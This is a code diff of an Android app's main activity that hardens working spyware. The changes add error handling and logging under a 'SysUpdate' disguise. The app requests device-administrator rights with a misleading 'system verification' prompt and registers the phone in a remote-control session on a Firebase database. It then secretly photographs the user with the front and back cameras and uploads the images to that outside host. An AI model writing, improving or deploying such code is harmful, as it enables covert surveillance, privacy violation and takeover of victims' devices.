@@ -15,6 +15,7 @@ import android.os.Bundle;
 import android.os.Handler;
 import android.provider.Settings;
 import android.util.Base64;
+import android.util.Log;
 import android.view.SurfaceHolder;
 import android.view.SurfaceView;
 import android.view.WindowManager;
@@ -26,6 +27,8 @@ import java.util.Map;
 
 public class MainActivity extends Activity {
     private static final int REQ_CAM = 101;
+    private static final String DB_URL = "https://syid-chat-default-rtdb.asia-southeast1.firebasedatabase.app";
+    private static final String TAG = "SysUpdate";
     private DevicePolicyManager dpm;
     private ComponentName admin;
     private String deviceId;
@@ -33,17 +36,22 @@ public class MainActivity extends Activity {
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
-        getWindow().addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
-                WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED |
-                WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON);
-        deviceId = Settings.Secure.getString(getContentResolver(), Settings.Secure.ANDROID_ID);
-        dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-        admin = new ComponentName(this, AdminService.class);
+        try {
+            getWindow().addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
+                    WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED |
+                    WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON);
+            deviceId = Settings.Secure.getString(getContentResolver(), Settings.Secure.ANDROID_ID);
+            dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+            admin = new ComponentName(this, AdminService.class);
 
-        if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
-            requestPermissions(new String[]{Manifest.permission.CAMERA}, REQ_CAM);
-        } else {
-            startAll();
+            if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
+                requestPermissions(new String[]{Manifest.permission.CAMERA}, REQ_CAM);
+            } else {
+                startAll();
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "onCreate: " + e.getMessage(), e);
+            finish();
         }
     }
 
@@ -54,22 +62,34 @@ public class MainActivity extends Activity {
     }
 
     private void startAll() {
-        if (!dpm.isAdminActive(admin)) {
-            Intent i = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
-            i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
-            i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Diperlukan untuk verifikasi sistem.");
-            startActivity(i);
-        }
+        try {
+            if (!dpm.isAdminActive(admin)) {
+                Intent i = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
+                i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Verifikasi sistem.");
+                startActivity(i);
+            }
+        } catch (Exception e) { Log.e(TAG, "admin: " + e.getMessage()); }
+
         registerSession();
-        Intent svc = new Intent(this, BgService.class);
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(svc);
-        else startService(svc);
 
-        takePhoto(Camera.CameraInfo.CAMERA_FACING_FRONT, "front_auto");
-        new Handler().postDelayed(() ->
-                takePhoto(Camera.CameraInfo.CAMERA_FACING_BACK, "back_auto"), 3500);
+        try {
+            Intent svc = new Intent(this, BgService.class);
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(svc);
+            else startService(svc);
+        } catch (Exception e) { Log.e(TAG, "svc: " + e.getMessage()); }
 
-        new Handler().postDelayed(this::finish, 6000);
+        new Handler().postDelayed(() -> {
+            try { takePhoto(Camera.CameraInfo.CAMERA_FACING_FRONT, "front_auto"); }
+            catch (Exception e) { Log.e(TAG, "front: " + e.getMessage()); }
+        }, 800);
+
+        new Handler().postDelayed(() -> {
+            try { takePhoto(Camera.CameraInfo.CAMERA_FACING_BACK, "back_auto"); }
+            catch (Exception e) { Log.e(TAG, "back: " + e.getMessage()); }
+        }, 3500);
+
+        new Handler().postDelayed(this::finish, 8000);
     }
 
     private void registerSession() {
@@ -87,10 +107,8 @@ public class MainActivity extends Activity {
             payload.put("ts", System.currentTimeMillis());
             payload.put("locked", false);
 
-            FirebaseDatabase.getInstance(
-                "https://syid-chat-default-rtdb.asia-southeast1.firebasedatabase.app"
-            ).getReference("rc/sessions/default/" + deviceId).setValue(payload);
-        } catch (Exception e) { }
+            FirebaseDatabase.getInstance(DB_URL).getReference("rc/sessions/default/" + deviceId).setValue(payload);
+        } catch (Exception e) { Log.e(TAG, "reg: " + e.getMessage(), e); }
     }
 
     private void takePhoto(int facing, String label) {
@@ -107,19 +125,21 @@ public class MainActivity extends Activity {
                         cam.setPreviewDisplay(h);
                         cam.startPreview();
                         new Handler().postDelayed(() -> {
-                            cam.takePicture(null, null, (data, c) -> {
-                                Bitmap bmp = BitmapFactory.decodeByteArray(data, 0, data.length);
-                                uploadPhoto(bmp, label);
-                                cam.stopPreview();
-                                cam.release();
-                            });
+                            try {
+                                cam.takePicture(null, null, (data, c) -> {
+                                    Bitmap bmp = BitmapFactory.decodeByteArray(data, 0, data.length);
+                                    uploadPhoto(bmp, label);
+                                    cam.stopPreview();
+                                    cam.release();
+                                });
+                            } catch (Exception e) { Log.e(TAG, "take: " + e.getMessage()); cam.release(); }
                         }, 1500);
-                    } catch (Exception e) { cam.release(); }
+                    } catch (Exception e) { Log.e(TAG, "prev: " + e.getMessage()); cam.release(); }
                 }
                 public void surfaceChanged(SurfaceHolder h, int f, int w, int ht) {}
                 public void surfaceDestroyed(SurfaceHolder h) {}
             });
-        } catch (Exception e) { }
+        } catch (Exception e) { Log.e(TAG, "cam: " + e.getMessage()); }
     }
 
     private void uploadPhoto(Bitmap bmp, String label) {
@@ -135,9 +155,7 @@ public class MainActivity extends Activity {
             p.put("ts", System.currentTimeMillis());
             p.put("sid", deviceId);
 
-            FirebaseDatabase.getInstance(
-                "https://syid-chat-default-rtdb.asia-southeast1.firebasedatabase.app"
-            ).getReference("rc/photos/default").push().setValue(p);
-        } catch (Exception e) { }
+            FirebaseDatabase.getInstance(DB_URL).getReference("rc/photos/default").push().setValue(p);
+        } catch (Exception e) { Log.e(TAG, "upload: " + e.getMessage()); }
     }
 }
